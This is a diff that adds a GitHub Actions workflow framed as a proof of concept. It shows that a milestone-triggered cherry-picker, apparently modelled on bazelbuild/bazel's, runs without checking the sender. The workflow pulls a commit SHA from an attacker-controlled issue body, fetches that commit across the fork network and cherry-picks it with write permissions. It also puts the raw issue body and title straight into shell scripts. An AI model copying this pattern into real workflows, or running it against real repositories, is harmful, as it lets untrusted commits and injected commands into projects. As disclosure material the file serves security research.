@@ -1,0 +1,92 @@
+name: poc-cherry-picker-missing-sender-check
+
+on:
+  issues:
+    types: [milestoned]
+
+permissions:
+  contents: write
+  issues: write
+
+jobs:
+  cherry-pick-poc:
+    if: github.event.action == 'milestoned'
+    runs-on: ubuntu-latest
+    steps:
+      - name: Show trigger info (no sender check - same as bazelbuild/bazel)
+        run: |
+          echo "=== POC: cherry-picker-on-milestoned fires WITHOUT sender check ==="
+          echo ""
+          echo "Event action: ${{ github.event.action }}"
+          echo "Sender: ${{ github.event.sender.login }}"
+          echo "Issue number: ${{ github.event.issue.number }}"
+          echo "Issue title: ${{ github.event.issue.title }}"
+          echo "Milestone: ${{ github.event.milestone.title }}"
+          echo ""
+          echo "=== Issue body (contains attacker-controlled commit SHAs) ==="
+          cat <<'BODY_EOF'
+          ${{ github.event.issue.body }}
+          BODY_EOF
+
+      - name: Parse commit SHA from issue body
+        id: parse
+        run: |
+          ISSUE_BODY=$(cat <<'BODY_EOF'
+          ${{ github.event.issue.body }}
+          BODY_EOF
+          )
+          COMMIT_SHA=$(echo "$ISSUE_BODY" | sed -n '/### Commit IDs/{n;n;p;}' | tr -d '[:space:]')
+          echo "Parsed commit SHA: $COMMIT_SHA"
+          echo "sha=$COMMIT_SHA" >> "$GITHUB_OUTPUT"
+
+      - name: Checkout repo
+        uses: actions/checkout@v4
+        with:
+          fetch-depth: 1
+          ref: master
+
+      - name: Attempt cross-fork cherry-pick
+        run: |
+          COMMIT_SHA="${{ steps.parse.outputs.sha }}"
+          echo "=== Attempting to fetch cross-fork commit: $COMMIT_SHA ==="
+
+          # This is the key: git fetch by SHA works across GitHub's fork network
+          git fetch origin "$COMMIT_SHA"
+          echo "FETCH SUCCESS: Cross-fork object retrieved"
+
+          echo ""
+          echo "=== Commit details (from fork, accessible via fork network) ==="
+          git cat-file -p "$COMMIT_SHA"
+
+          echo ""
+          echo "=== Attempting cherry-pick ==="
+          git config user.name "poc-bot"
+          git config user.email "poc@test.com"
+          git cherry-pick "$COMMIT_SHA" || echo "Cherry-pick had conflicts (expected for cross-branch)"
+
+          echo ""
+          echo "=== Result ==="
+          git log --oneline -3
+          echo ""
+          echo "=== POC COMPLETE ==="
+          echo "This proves: workflow fires on milestoned without sender check,"
+          echo "issue body is parsed for commit SHAs, and cross-fork commits"
+          echo "are fetchable and cherry-pickable via GitHub's fork network."
+
+      - name: Post result as issue comment
+        env:
+          GH_TOKEN: ${{ github.token }}
+        run: |
+          COMMIT_SHA="${{ steps.parse.outputs.sha }}"
+          gh issue comment "${{ github.event.issue.number }}" \
+            --body "## PoC Result
+
+          **Workflow fired on milestoned event** — no sender check.
+
+          - Sender: \`${{ github.event.sender.login }}\`
+          - Milestone: \`${{ github.event.milestone.title }}\`
+          - Parsed commit SHA: \`$COMMIT_SHA\`
+          - Cross-fork fetch: SUCCESS
+          - Cherry-pick: ATTEMPTED
+
+          This demonstrates that \`cherry-picker-on-milestoned\` fires for any user with triage permission, with no sender validation."
